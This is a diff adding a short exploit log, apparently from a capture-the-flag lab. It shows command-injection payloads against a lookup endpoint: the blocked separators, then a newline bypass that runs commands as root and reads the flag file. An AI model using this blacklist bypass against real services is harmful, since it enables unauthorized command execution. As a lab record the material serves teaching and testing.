@@ -1,0 +1,13 @@
+[*] Normal use
+    localhost: (200, {'output': '127.0.0.1       localhost\n'})
+[*] Classic separators
+    'x; id': (400, {'error': "character ';' not allowed"})
+    'x && id': (400, {'error': "character '&' not allowed"})
+    'x | id': (400, {'error': "character '|' not allowed"})
+    'x `id`': (400, {'error': "character '`' not allowed"})
+    'x $(id)': (400, {'error': "character '$' not allowed"})
+[*] Newline (%0a) is not in the blacklist
+    x\nid: (200, {'output': 'uid=0(root) gid=0(root) groups=0(root)\n'})
+    x\nls: {'output': 'deser_flag.txt\nflag.txt\nssti_flag.txt\ntraversal_flag.txt\nxxe_flag.txt\n'}
+    x\ncat flag.txt: {'output': 'FLAG{newline_is_a_command_separator}\n'}
+[+] FLAG: FLAG{newline_is_a_command_separator}
